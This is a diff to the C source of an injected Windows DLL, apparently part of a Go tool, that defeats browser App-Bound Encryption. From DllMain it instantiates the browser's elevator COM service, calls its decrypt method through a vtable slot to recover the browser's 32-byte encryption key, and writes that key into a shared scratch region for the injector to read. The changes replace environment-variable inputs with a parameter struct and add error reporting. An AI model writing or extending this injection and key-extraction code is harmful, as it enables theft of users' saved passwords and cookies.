@@ -2,22 +2,14 @@
 #include <windows.h>
 #include <objbase.h>
 #include <oaidl.h>
-#include <wincrypt.h>
 #include <string.h>
 
 #include "bootstrap.h"
 
-#define ENV_ENC_B64 "HBD_ABE_ENC_B64"
-#define ENV_ENC_MAX 8192
-
-#define ENV_IDS     "HBD_ABE_IDS"
-#define ENV_IDS_MAX 1024
-#define MAX_IIDS    4
-
-// AbeElevator is the identity Go sends in HBD_ABE_IDS, since only Go knows which channel a path belongs to.
+// AbeElevator is the elevator identity the injector passes in, since only Go knows which channel a path belongs to.
 typedef struct {
     GUID         clsid;
-    GUID         iids[MAX_IIDS];
+    GUID         iids[ABE_MAX_IIDS];
     unsigned int iidCount;
     unsigned int slot;
 } AbeElevator;
@@ -29,12 +21,12 @@ typedef struct {
     BSTR    plain;   // 32-byte BSTR on success; NULL otherwise. Caller owns.
 } extract_result;
 
-static void DoExtractKey(BYTE *imageBase);
-static extract_result extract_key_inner(void);
-static void publish_key(BYTE *imageBase, const BYTE *plain);
-static void publish_error(BYTE *imageBase, BYTE code, HRESULT hr, DWORD comErr);
-static BOOL Base64DecodeStack(const char *b64, BYTE *out_buf, DWORD *out_len);
-static BOOL ParseElevator(const BYTE *blob, DWORD len, AbeElevator *out);
+static void DoExtractKey(const BootstrapParams *params);
+static extract_result extract_key_inner(const BootstrapParams *params);
+static void publish_key(BYTE *scratch, const BYTE *plain);
+static void publish_error(BYTE *scratch, BYTE code, HRESULT hr, DWORD comErr, UINT keyLen);
+static BOOL ParseElevator(const BYTE *blob, uintptr_t len, AbeElevator *out);
+static BOOL IsIidMissing(HRESULT hr);
 static HRESULT CallDecryptDataBySlot(IUnknown *pObj, unsigned int vtblIndex,
                                       const BSTR bstrEnc, BSTR *pOut, DWORD *pErr);
 
@@ -43,27 +35,32 @@ BOOL WINAPI DllMain(HINSTANCE hInstance, DWORD dwReason, LPVOID lpReserved)
     if (dwReason == DLL_PROCESS_ATTACH) {
         DisableThreadLibraryCalls(hInstance);
         if (lpReserved != NULL) {
-            DoExtractKey((BYTE *)lpReserved);
+            DoExtractKey((const BootstrapParams *)lpReserved);
         }
     }
     return TRUE;
 }
 
 // DoExtractKey reports through the scratch region the Go injector reads: the key on success, else an ABE_ERR_* code.
-static void DoExtractKey(BYTE *imageBase)
+static void DoExtractKey(const BootstrapParams *params)
 {
+    if (!params || !params->scratch_base) return;
+    BYTE *scratch = (BYTE *)params->scratch_base;
+
     HRESULT initHr = CoInitializeEx(NULL, COINIT_APARTMENTTHREADED);
     BOOL weInited = SUCCEEDED(initHr);
 
-    extract_result r = extract_key_inner();
+    extract_result r = extract_key_inner(params);
 
-    if (r.errCode == ABE_ERR_OK && r.plain != NULL &&
-        SysStringByteLen(r.plain) == BOOTSTRAP_KEY_LEN) {
-        publish_key(imageBase, (const BYTE *)r.plain);
-    } else if (r.errCode == ABE_ERR_OK && r.plain != NULL) {
-        publish_error(imageBase, ABE_ERR_KEY_LEN, r.hr, 0);
+    if (r.errCode == ABE_ERR_OK && r.plain != NULL) {
+        UINT keyLen = SysStringByteLen(r.plain);
+        if (keyLen == BOOTSTRAP_KEY_LEN) {
+            publish_key(scratch, (const BYTE *)r.plain);
+        } else {
+            publish_error(scratch, ABE_ERR_KEY_LEN, r.hr, r.comErr, keyLen);
+        }
     } else {
-        publish_error(imageBase, r.errCode, r.hr, r.comErr);
+        publish_error(scratch, r.errCode, r.hr, r.comErr, 0);
     }
 
     if (r.plain) {
@@ -76,44 +73,26 @@ static void DoExtractKey(BYTE *imageBase)
     }
 }
 
-static extract_result extract_key_inner(void)
+static extract_result extract_key_inner(const BootstrapParams *params)
 {
     extract_result r = {0, 0, ABE_ERR_OK, NULL};
 
-    char idsB64[ENV_IDS_MAX];
-    DWORD idsLen = GetEnvironmentVariableA(ENV_IDS, idsB64, ENV_IDS_MAX);
-    if (idsLen == 0 || idsLen >= ENV_IDS_MAX) {
-        r.errCode = ABE_ERR_IDS_MISSING;
+    const BYTE *elevatorBlob = (const BYTE *)params->elevator;
+    const BYTE *encKey = (const BYTE *)params->encrypted_key;
+    if (!elevatorBlob || params->elevator_len == 0 ||
+        !encKey || params->encrypted_key_len == 0 ||
+        params->encrypted_key_len > (uintptr_t)0xFFFFFFFFu) {
+        r.errCode = ABE_ERR_PARAMS;
         return r;
     }
-    BYTE idsBlob[ENV_IDS_MAX];
-    DWORD idsBlobLen = ENV_IDS_MAX;
+
     AbeElevator elevator;
-    if (!Base64DecodeStack(idsB64, idsBlob, &idsBlobLen) ||
-        !ParseElevator(idsBlob, idsBlobLen, &elevator)) {
-        r.errCode = ABE_ERR_IDS_PARSE;
+    if (!ParseElevator(elevatorBlob, params->elevator_len, &elevator)) {
+        r.errCode = ABE_ERR_ELEVATOR_PARSE;
         return r;
     }
 
-    char envEnc[ENV_ENC_MAX];
-    DWORD envEncLen = GetEnvironmentVariableA(ENV_ENC_B64, envEnc, ENV_ENC_MAX);
-    if (envEncLen == 0 || envEncLen >= ENV_ENC_MAX) {
-        r.errCode = ABE_ERR_ENV_MISSING;
-        return r;
-    }
-
-    BYTE encKey[ENV_ENC_MAX];
-    DWORD encKeyLen = ENV_ENC_MAX;
-    if (!Base64DecodeStack(envEnc, encKey, &encKeyLen) || encKeyLen == 0) {
-        SecureZeroMemory(encKey, ENV_ENC_MAX);
-        SecureZeroMemory(envEnc, ENV_ENC_MAX);
-        r.errCode = ABE_ERR_BASE64;
-        return r;
-    }
-
-    BSTR bstrEnc = SysAllocStringByteLen((LPCSTR)encKey, encKeyLen);
-    SecureZeroMemory(encKey, ENV_ENC_MAX);
-    SecureZeroMemory(envEnc, ENV_ENC_MAX);
+    BSTR bstrEnc = SysAllocStringByteLen((LPCSTR)encKey, (UINT)params->encrypted_key_len);
     if (!bstrEnc) {
         r.errCode = ABE_ERR_BSTR_ALLOC;
         return r;
@@ -122,24 +101,44 @@ static extract_result extract_key_inner(void)
     // Browsers deregister an elevator IID when they rotate it, so the newest that still answers wins.
     IUnknown *pObj = NULL;
     HRESULT hr = E_FAIL;
+    HRESULT missingHr = E_NOINTERFACE;
+    HRESULT otherHr = E_FAIL;
+    BOOL hasOther = FALSE;
     for (unsigned int i = 0; i < elevator.iidCount && !pObj; ++i) {
-        hr = CoCreateInstance(&elevator.clsid, NULL, CLSCTX_LOCAL_SERVER,
-                              &elevator.iids[i], (void **)&pObj);
-        if (FAILED(hr)) pObj = NULL;
+        HRESULT attempt = CoCreateInstance(&elevator.clsid, NULL, CLSCTX_LOCAL_SERVER,
+                                           &elevator.iids[i], (void **)&pObj);
+        if (SUCCEEDED(attempt)) {
+            hr = attempt;
+            break;
+        }
+        pObj = NULL;
+        if (IsIidMissing(attempt)) {
+            missingHr = attempt;
+        } else if (!hasOther) {
+            otherHr = attempt;
+            hasOther = TRUE;
+        }
     }
     if (!pObj) {
         SysFreeString(bstrEnc);
-        r.hr = hr;
+        r.hr = hasOther ? otherHr : missingHr;
         r.errCode = ABE_ERR_COM_CREATE;
         return r;
     }
 
-    CoSetProxyBlanket(pObj,
-                       RPC_C_AUTHN_DEFAULT, RPC_C_AUTHZ_DEFAULT,
-                       COLE_DEFAULT_PRINCIPAL,
-                       RPC_C_AUTHN_LEVEL_PKT_PRIVACY,
-                       RPC_C_IMP_LEVEL_IMPERSONATE,
-                       NULL, EOAC_DYNAMIC_CLOAKING);
+    hr = CoSetProxyBlanket(pObj,
+                           RPC_C_AUTHN_DEFAULT, RPC_C_AUTHZ_DEFAULT,
+                           COLE_DEFAULT_PRINCIPAL,
+                           RPC_C_AUTHN_LEVEL_PKT_PRIVACY,
+                           RPC_C_IMP_LEVEL_IMPERSONATE,
+                           NULL, EOAC_DYNAMIC_CLOAKING);
+    if (FAILED(hr)) {
+        pObj->lpVtbl->Release(pObj);
+        SysFreeString(bstrEnc);
+        r.hr = hr;
+        r.errCode = ABE_ERR_PROXY_BLANKET;
+        return r;
+    }
 
     BSTR bstrPlain = NULL;
     DWORD comErr = 0;
@@ -161,52 +160,50 @@ static extract_result extract_key_inner(void)
     return r;
 }
 
-static void publish_key(BYTE *imageBase, const BYTE *plain)
+static void publish_key(BYTE *scratch, const BYTE *plain)
 {
     // Write key before status; Go reads key only after status == READY.
     for (UINT i = 0; i < BOOTSTRAP_KEY_LEN; ++i) {
-        imageBase[BOOTSTRAP_KEY_OFFSET + i] = plain[i];
+        scratch[BOOTSTRAP_KEY_OFFSET + i] = plain[i];
     }
     MemoryBarrier();
-    imageBase[BOOTSTRAP_KEY_STATUS_OFFSET] = BOOTSTRAP_KEY_STATUS_READY;
+    scratch[BOOTSTRAP_KEY_STATUS_OFFSET] = BOOTSTRAP_KEY_STATUS_READY;
 }
 
-static void publish_error(BYTE *imageBase, BYTE code, HRESULT hr, DWORD comErr)
+static void publish_error(BYTE *scratch, BYTE code, HRESULT hr, DWORD comErr, UINT keyLen)
 {
-    *(volatile BYTE  *)(imageBase + BOOTSTRAP_EXTRACT_ERR_CODE_OFFSET) = code;
-    *(volatile DWORD *)(imageBase + BOOTSTRAP_HRESULT_OFFSET)          = (DWORD)hr;
-    *(volatile DWORD *)(imageBase + BOOTSTRAP_COMERR_OFFSET)           = comErr;
+    *(volatile DWORD *)(scratch + BOOTSTRAP_ACTUAL_KEY_LEN_OFFSET) = (DWORD)keyLen;
+    *(volatile BYTE  *)(scratch + BOOTSTRAP_EXTRACT_ERR_CODE_OFFSET) = code;
+    *(volatile DWORD *)(scratch + BOOTSTRAP_HRESULT_OFFSET)          = (DWORD)hr;
+    *(volatile DWORD *)(scratch + BOOTSTRAP_COMERR_OFFSET)           = comErr;
 }
 
-static BOOL Base64DecodeStack(const char *b64, BYTE *out_buf, DWORD *out_len)
+// ParseElevator reads the blob packElevator writes: slot, count, CLSID, IIDs, at the offsets bootstrap_layout.h fixes.
+static BOOL ParseElevator(const BYTE *blob, uintptr_t len, AbeElevator *out)
 {
-    DWORD flags = 0;
-    DWORD skip = 0;
-    return CryptStringToBinaryA(b64, 0, CRYPT_STRING_BASE64,
-                                 out_buf, out_len, &skip, &flags);
-}
-
-// ParseElevator reads the blob packElevator in abe_windows.go writes: slot, count, CLSID, IIDs.
-static BOOL ParseElevator(const BYTE *blob, DWORD len, AbeElevator *out)
-{
-    if (len < 2 + sizeof(GUID)) {
+    if (len < ABE_ELEVATOR_IIDS_OFFSET) {
         return FALSE;
     }
-    unsigned int slot = blob[0];
-    unsigned int count = blob[1];
-    if (count == 0 || count > MAX_IIDS) {
+    unsigned int slot = blob[ABE_ELEVATOR_SLOT_OFFSET];
+    unsigned int count = blob[ABE_ELEVATOR_COUNT_OFFSET];
+    if (count == 0 || count > ABE_MAX_IIDS) {
         return FALSE;
     }
-    if (len != 2 + sizeof(GUID) + count * sizeof(GUID)) {
+    if (len != (uintptr_t)ABE_ELEVATOR_IIDS_OFFSET + (uintptr_t)count * sizeof(GUID)) {
         return FALSE;
     }
     out->slot = slot;
     out->iidCount = count;
-    memcpy(&out->clsid, blob + 2, sizeof(GUID));
+    memcpy(&out->clsid, blob + ABE_ELEVATOR_CLSID_OFFSET, sizeof(GUID));
     for (unsigned int i = 0; i < count; ++i) {
-        memcpy(&out->iids[i], blob + 2 + sizeof(GUID) + i * sizeof(GUID), sizeof(GUID));
+        memcpy(&out->iids[i], blob + ABE_ELEVATOR_IIDS_OFFSET + i * sizeof(GUID), sizeof(GUID));
     }
     return TRUE;
+}
+
+static BOOL IsIidMissing(HRESULT hr)
+{
+    return hr == E_NOINTERFACE || hr == REGDB_E_IIDNOTREG;
 }
 
 // CallDecryptDataBySlot calls through the vtable slot so the payload need not declare each fork's COM interface.
